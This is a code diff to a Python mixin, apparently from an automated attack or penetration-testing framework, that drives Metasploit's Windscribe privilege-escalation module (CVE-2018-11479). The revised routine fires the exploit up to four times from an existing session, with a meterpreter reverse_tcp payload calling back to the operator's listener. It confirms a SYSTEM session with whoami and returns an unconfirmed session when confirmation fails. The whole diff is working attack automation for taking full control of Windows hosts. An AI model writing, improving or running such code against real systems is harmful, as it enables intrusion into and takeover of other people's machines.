@@ -218,6 +218,18 @@ class MsfModuleMixin:
                 return str(root_session)
         return None
 
+    def _session_is_system(self, session_id: Any) -> bool:
+        # Confirm a candidate session is really SYSTEM, independent of the
+        # session_host/target_host fields (which MsfClient notes are populated
+        # unreliably right after a privilege escalation). `whoami` on the new
+        # session reports `nt authority\system` when the escalation worked.
+        try:
+            whoami = self.run_shell_command(session_id, 'whoami', os='windows')
+        except Exception as exc:
+            self.logger.debug('pe_windscribe: whoami on session %s failed: %s', session_id, exc)
+            return False
+        return 'nt authority\\system' in whoami.lower()
+
     def privesc_windscribe(self, rhost: str, session_id: Any) -> str | None:
         # CVE-2018-11479: the Windscribe VPN client's WindscribeService runs as
         # LocalSystem and exposes a named pipe (\\.\pipe\WindscribeService) that
@@ -227,38 +239,86 @@ class MsfModuleMixin:
         # is installed, not because of any misconfiguration. The module is x86-only,
         # so it takes an x86 meterpreter payload, and it predates the
         # AutoCheck/ForceExploit mixin, so SESSION is the only option it accepts.
+        #
+        # The named-pipe trigger is flaky: a single run lands a session only about
+        # half the time (the service does not always launch the payload), so fire
+        # it up to four times. Each attempt uses its own LPORT (8182-8185) and its
+        # reverse handler is left running until the whole routine ends, so a
+        # callback that arrives after an attempt's poll window still reaches a live
+        # listener instead of the closed port of a torn-down handler.
 
-        sessions_before = set(self.get_sessions().keys())
+        # The SYSTEM session lands on the same machine as the session we escalate
+        # from, so also match against that host: the post-privesc host fields are
+        # unreliable, and this gives a second thing to match on.
+        before_sessions = self.get_sessions()
+        parent_host = before_sessions.get(str(session_id), {}).get('session_host')
+        target_hosts = {host for host in (rhost, parent_host) if host}
 
-        # The named-pipe exploit is flaky: a single run lands a session only about
-        # half the time (the service does not always launch the payload), so run
-        # it a few times. Clear any stale reverse handler between tries so the
-        # payload's LPORT 8182 stays free to bind.
-        for attempt in range(4):
-            for jid in list(self.client.jobs.list.keys()):
+        sessions_before = set(before_sessions.keys())
+        # Only tidy up the handler jobs this routine creates; leave any other
+        # job (e.g. a payload-serving HTTP job, another host's handler) alone.
+        jobs_before = set(self.client.jobs.list.keys())
+
+        confirmed: str | None = None
+        fallback: str | None = None
+        try:
+            for attempt in range(4):
+                lport = 8182 + attempt
+                output = self.run_module(
+                                module_type = 'exploit',
+                                module_name = 'windows/local/windscribe_windscribeservice_priv_esc',
+                                module_params = {'SESSION': session_id},
+                                payload_name = 'windows/meterpreter/reverse_tcp',
+                                payload_params = {'LHOST': self.lhost, 'LPORT': lport},
+                        )
+                if output:
+                    for line in output.splitlines():
+                        lowered = line.lower()
+                        if ('no session was created' in lowered
+                                or 'exploit aborted' in lowered
+                                or 'not be exploited' in lowered):
+                            self.logger.info('pe_windscribe (attempt %d/4): %s', attempt + 1, line.strip())
+
+                for _ in range(20):
+                    time.sleep(3)
+                    # One snapshot per poll: calling get_sessions() repeatedly in
+                    # the comprehension races a session closing mid-poll, which
+                    # turned a dict index into a KeyError and crashed the routine.
+                    sessions = self.get_sessions()
+                    new_ids = set(sessions.keys()) - sessions_before
+                    host_matched = [s for s in new_ids
+                                    if sessions.get(s, {}).get('session_host') in target_hosts
+                                    or sessions.get(s, {}).get('target_host') in target_hosts]
+                    # Prefer host-matched sessions, but fall back to any new
+                    # session, since the host fields can be blank right after a
+                    # successful escalation; _session_is_system is the real check.
+                    pool = host_matched or sorted(new_ids, key=int)
+                    if host_matched:
+                        fallback = str(sorted(host_matched, key=int)[-1])
+                    for cand in sorted(pool, key=int, reverse=True):
+                        if self._session_is_system(cand):
+                            confirmed = str(cand)
+                            break
+                    if confirmed:
+                        break
+                if confirmed:
+                    break
+                self.logger.info('pe_windscribe produced no confirmed SYSTEM session (attempt %d/4); retrying', attempt + 1)
+        finally:
+            for jid in set(self.client.jobs.list.keys()) - jobs_before:
                 try:
                     self.client.jobs.stop(jid)
                 except Exception:
-                    pass
+                    self.logger.debug('pe_windscribe: failed to stop handler job %s', jid, exc_info=True)
 
-            self.run_module(
-                            module_type = 'exploit',
-                            module_name = 'windows/local/windscribe_windscribeservice_priv_esc',
-                            module_params = {'SESSION': session_id},
-                            payload_name = 'windows/meterpreter/reverse_tcp',
-                            payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
-                    )
-
-            for _ in range(12):
-                time.sleep(5)
-                new_sessions = set(self.get_sessions().keys()) - sessions_before
-                on_host = [s for s in new_sessions
-                           if self.get_sessions()[s].get('session_host') == rhost
-                           or self.get_sessions()[s].get('target_host') == rhost]
-                if on_host:
-                    return str(sorted(on_host, key=int)[-1])
-            self.logger.info('pe_windscribe produced no session (attempt %d/4); retrying', attempt + 1)
-
+        if confirmed:
+            return confirmed
+        if fallback is not None:
+            # A new session appeared on the target but whoami never confirmed
+            # SYSTEM (e.g. the command channel was unresponsive); hand it back
+            # rather than discard a probably-successful escalation.
+            self.logger.warning('pe_windscribe: returning session %s without SYSTEM confirmation', fallback)
+            return fallback
         return None
 
     def post_shell_to_meterpreter(self, session_id: Any) -> str | None:
